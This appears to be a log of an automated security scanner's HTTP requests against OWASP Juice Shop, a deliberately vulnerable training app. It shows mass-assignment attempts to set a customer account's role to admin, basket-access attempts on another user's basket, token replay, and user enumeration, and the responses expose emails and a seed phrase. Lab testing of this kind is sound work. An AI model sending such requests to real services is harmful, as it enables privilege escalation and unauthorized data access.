+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "identity": "none",
+          "kind": "mass_assignment",
+          "marker": "\"role\":\"admin\"",
+          "method": "PUT",
+          "path": "/api/Users/26",
+          "value": "admin"
+        },
+        "output": "ValueError: mass_assignment needs field, value (the privileged value to try), control_value (an ordinary value for the same field), and marker (the literal text, e.g. the field and value exactly as this API renders them, that would appear in the read-back ONLY if the privileged value took effect)",
+        "error": true,
+        "tokens_in": 5771,
+        "tokens_out": 1520
+      },
+      {
+        "step": 18,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "method": "GET",
+          "path": "/rest/user/whoami"
+        },
+        "output": "<artifact name=\"response R43\">\n{\"request_id\": \"R43\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"user\\\":{}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5771,
+        "tokens_out": 1520
+      },
+      {
+        "step": 19,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "role": "admin",
+            "username": "scantest"
+          },
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "method": "PUT",
+          "path": "/api/Users/26"
+        },
+        "output": "<artifact name=\"response R44\">\n{\"request_id\": \"R44\", \"status\": 401, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>UnauthorizedError: error:1E08010C:DECODER routines::unsupported</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>401</em> UnauthorizedError: error:1E08010C:DECODER routines::unsupported</h2>\\n      <ul id=\\\"stacktrace\\\"></ul>\\n    </div>\\n  </body>\\n</html>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 6496,
+        "tokens_out": 659
+      },
+      {
+        "step": 20,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "email": "scantest@juice.local",
+            "password": "Passw0rd!Scan1"
+          },
+          "method": "POST",
+          "path": "/rest/user/login"
+        },
+        "output": "<artifact name=\"response R45\">\n{\"request_id\": \"R45\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"authentication\\\":{\\\"token\\\":\\\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4\\\",\\\"bid\\\":6,\\\"umail\\\":\\\"scantest@juice.local\\\"}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1215,
+        "tokens_out": 1545
+      },
+      {
+        "step": 20,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "method": "GET",
+          "path": "/api/Users"
+        },
+        "output": "<artifact name=\"response R46\">\n{\"request_id\": \"R46\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"admin@juice-sh.op\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/defaultAdmin.png\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":2,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"jim@juice-sh.op\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":3,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"bender@juice-sh.op\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":4,\\\"username\\\":\\\"bkimminich\\\",\\\"email\\\":\\\"bjoern.kimminich@gmail.com\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1215,
+        "tokens_out": 1545
+      },
+      {
+        "step": 21,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "role": "admin",
+            "username": "scantest"
+          },
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "PUT",
+          "path": "/api/Users/26"
+        },
+        "output": "<artifact name=\"response R47\">\n{\"request_id\": \"R47\", \"status\": 401, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>UnauthorizedError: error:1E08010C:DECODER routines::unsupported</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>401</em> UnauthorizedError: error:1E08010C:DECODER routines::unsupported</h2>\\n      <ul id=\\\"stacktrace\\\"></ul>\\n    </div>\\n  </body>\\n</html>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1850,
+        "tokens_out": 734
+      },
+      {
+        "step": 22,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/metrics"
+        },
+        "output": "<artifact name=\"response R48\">\n{\"request_id\": \"R48\", \"status\": 200, \"headers\": {\"Content-Type\": \"text/plain; version=0.0.4; charset=utf-8\"}, \"body\": \"# HELP juiceshop_llm_input_tokens_total Number of total input tokens processed\\n# TYPE juiceshop_llm_input_tokens_total counter\\njuiceshop_llm_input_tokens_total{app=\\\"juiceshop\\\"} 0\\n\\n# HELP juiceshop_llm_input_tokens Number of input tokens processed\\n# TYPE juiceshop_llm_input_tokens counter\\n\\n# HELP juiceshop_llm_output_tokens_total Number of total output tokens processed\\n# TYPE juiceshop_llm_output_tokens_total counter\\njuiceshop_llm_output_tokens_total{app=\\\"juiceshop\\\"} 0\\n\\n# HELP juiceshop_llm_output_tokens Number of output tokens processed\\n# TYPE juiceshop_llm_output_tokens counter\\n\\n# HELP juiceshop_llm_tool_calls_total Number of tool calls made\\n# TYPE juiceshop_llm_tool_calls_total counter\\n\\n# HELP file_uploads_count Total number of successful file uploads grouped by file type.\\n# TYPE file_uploads_count counter\\n\\n# HELP file_upload_errors Total number of failed file uploads grouped by file type.\\n# TYPE file_upload_errors counter\\n\\n# HELP http_requests_count Total HTTP request count grouped \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 9062,
+        "tokens_out": 1322
+      },
+      {
+        "step": 22,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "basketId": 1,
+            "productId": 1,
+            "quantity": 1
+          },
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "POST",
+          "path": "/api/BasketItems"
+        },
+        "output": "<artifact name=\"response R49\">\n{\"request_id\": \"R49\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: WHERE parameter &quot;ProductId&quot; has invalid &quot;undefined&quot; value</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: WHERE parameter &quot;ProductId&quot; has invalid &quot;undefined&quot; value</h2>\\n      <ul id=\\\"stacktrace\\\"\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 9062,
+        "tokens_out": 1322
+      },
+      {
+        "step": 23,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "BasketId": 1,
+            "ProductId": 1,
+            "quantity": 1
+          },
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "POST",
+          "path": "/api/BasketItems"
+        },
+        "output": "<artifact name=\"response R50\">\n{\"request_id\": \"R50\", \"status\": 401, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"{'error' : 'Invalid BasketId'}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1582,
+        "tokens_out": 919
+      },
+      {
+        "step": 24,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "GET",
+          "path": "/api/Feedbacks"
+        },
+        "output": "<artifact name=\"response R51\">\n{\"request_id\": \"R51\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"UserId\\\":1,\\\"id\\\":1,\\\"comment\\\":\\\"I love this shop! Best products in town! Highly recommended! (***in@juice-sh.op)\\\",\\\"rating\\\":5,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.145Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.145Z\\\"},{\\\"UserId\\\":2,\\\"id\\\":2,\\\"comment\\\":\\\"Great shop! Awesome service! (***@juice-sh.op)\\\",\\\"rating\\\":4,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.148Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.148Z\\\"},{\\\"UserId\\\":3,\\\"id\\\":3,\\\"comment\\\":\\\"Nothing useful available here! (***der@juice-sh.op)\\\",\\\"rating\\\":1,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.151Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.151Z\\\"},{\\\"UserId\\\":21,\\\"id\\\":4,\\\"comment\\\":\\\"Please send me the juicy chatbot NFT in my wallet at /juicy-nft : \\\\\\\"purpose betray marriage blame crunch monitor spin slide donate sport lift clutch\\\\\\\" (***ereum@juice-sh.op)\\\",\\\"rating\\\":1,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.187Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.187Z\\\"},{\\\"UserId\\\":null,\\\"id\\\":5,\\\"comment\\\":\\\"Incompetent customer support! Can't even upload photo of broken purchase!<br /><em>Support Team: Sor\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 7435,
+        "tokens_out": 1723
+      },
+      {
+        "step": 24,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "GET",
+          "path": "/rest/basket/6"
+        },
+        "output": "<artifact name=\"response R52\">\n{\"request_id\": \"R52\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":6,\\\"coupon\\\":null,\\\"UserId\\\":26,\\\"createdAt\\\":\\\"2026-12-22T07:19:32.589Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:19:32.589Z\\\",\\\"Products\\\":[]}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 7435,
+        "tokens_out": 1723
+      },
+      {
+        "step": 25,
+        "tool": "http_request",
+        "input": {
+          "headers": {
